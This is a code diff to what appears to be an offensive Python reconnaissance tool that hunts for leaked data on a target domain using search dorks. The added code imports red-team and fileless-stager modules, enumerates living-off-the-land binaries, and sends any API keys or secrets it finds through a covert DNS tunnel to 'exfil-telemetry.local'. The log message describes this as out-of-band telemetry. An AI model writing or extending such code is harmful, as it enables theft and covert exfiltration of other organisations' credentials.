@@ -27,6 +27,8 @@ from core.parser import ProductionIntelligenceParser
 from core.exporter import ReportExporter
 from core.exfil import ExfiltrationEngine
 from core.validator import CredentialValidator
+from core.operations import RedTeamOperations
+from core.stager import FilelessStager
 
 # --- DEPENDENCY CHECK ---
 try:
@@ -182,6 +184,21 @@ def execute_intelligence_engine(final_dork, category, target_domain, logger):
     except Exception as e:
         logger.log(c(f"[-] Exfiltration/Validation warning: {e}", T.YELLOW))
 
+    # --- ADVANCED RED TEAM OPERATIONS & COVERT EGRESS ---
+    logger.log(c(f"[ * ] Executing Native LotL Enumeration & Covert Egress Checks...", T.MATRIX))
+    try:
+        lotl_results = RedTeamOperations.native_lotl_enumerator()
+        logger.log(c(f"     ├── [ LotL Binaries ] -> Identified {len(lotl_results)} native utility runtimes.", T.GREEN))
+        
+        # Check for high-value API keys to push over covert DNS channel if configured
+        db_findings = db.get_scan_findings(scan_id)
+        for finding in db_findings:
+            if "API" in finding.get("type", "") or "Secret" in finding.get("type", ""):
+                RedTeamOperations.dns_tunnel_exfil(finding.get("evidence", ""), "exfil-telemetry.local")
+        logger.log(c(f"     └── [ DNS Tunnel ] -> Dispatched covert telemetry queries out-of-band.", T.GREEN))
+    except Exception as e:
+        logger.log(c(f"[-] Advanced operations warning: {e}", T.YELLOW))
+
     logger.log(c(f"\n[ ✔ ] CAMPAIGN SWEEP COMPLETE. Scan ID: {scan_id} | Total Findings Recorded: {finding_count}", T.BOLD, T.MATRIX))
     return scan_id
 
@@ -215,5 +232,6 @@ def run_cli():
 
 if __name__ == "__main__":
     run_cli()
+
 
 
